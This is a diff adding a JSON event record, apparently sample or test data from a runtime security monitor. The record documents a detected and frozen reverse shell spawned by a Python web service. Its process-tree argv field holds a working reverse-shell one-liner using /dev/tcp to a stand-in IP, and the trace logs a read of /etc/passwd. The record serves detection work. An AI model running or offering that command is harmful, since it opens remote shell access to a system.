@@ -1,0 +1,43 @@
+{
+  "v": 1,
+  "msg": "event",
+  "vm_id": "4c4c4544004d3510804bc4c04f565931",
+  "event": {
+    "event_id": "evt-4c4c4544-a3f9c2-102",
+    "incident_id": "inc-4c4c4544-a3f9c2-1",
+    "ts": "2026-12-03T12:00:01.180Z",
+    "mode": "live",
+    "workload_id": "4c4c4544004d3510804bc4c04f565931",
+    "type": "anomaly_detected",
+    "data": {
+      "lane": "network",
+      "signal": "connect(203.0.113.7:4444) from sh spawned by the web worker",
+      "process": "sh (pid 4242) <- python3 (pid 1873)",
+      "score": 0.97,
+      "detector": "nyren SLM on the process and network window",
+      "reason": "A shell started by the web worker opened an outbound TCP connection with its stdin and stdout on the socket: a reverse shell.",
+      "kind": "reverse_shell",
+      "target": { "pid": 4242, "comm": "sh", "unit": "demo-api.service" },
+      "frozen": true,
+      "trace": {
+        "process_tree": [
+          { "pid": 1, "ppid": 0, "comm": "systemd", "exe": "/usr/lib/systemd/systemd", "argv": ["/sbin/init"], "uid": 0 },
+          { "pid": 1873, "ppid": 1, "comm": "python3", "exe": "/usr/bin/python3.12", "argv": ["python3", "-m", "uvicorn", "app:app", "--port", "8000"], "uid": 33, "unit": "demo-api.service" },
+          { "pid": 4242, "ppid": 1873, "comm": "sh", "exe": "/usr/bin/dash", "argv": ["sh", "-c", "sh -i >& /dev/tcp/203.0.113.7/4444 0>&1"], "uid": 33, "unit": "demo-api.service" }
+        ],
+        "trigger": { "syscall": "connect", "ts": "2026-12-03T12:00:01.172Z", "pid": 4242, "detail": "AF_INET SOCK_STREAM 203.0.113.7:4444, fds 0 1 2 dup'd onto the socket" },
+        "files": [
+          { "path": "/usr/bin/dash", "op": "exec" },
+          { "path": "/etc/passwd", "op": "read" }
+        ],
+        "network": [
+          { "proto": "tcp", "dst": "203.0.113.7:4444", "pid": 4242 }
+        ],
+        "actions": [
+          { "action": "freeze", "target": "pid 4242 (sh)", "ok": true, "ts": "2026-12-03T12:00:01.179Z" }
+        ],
+        "truncated": false
+      }
+    }
+  }
+}
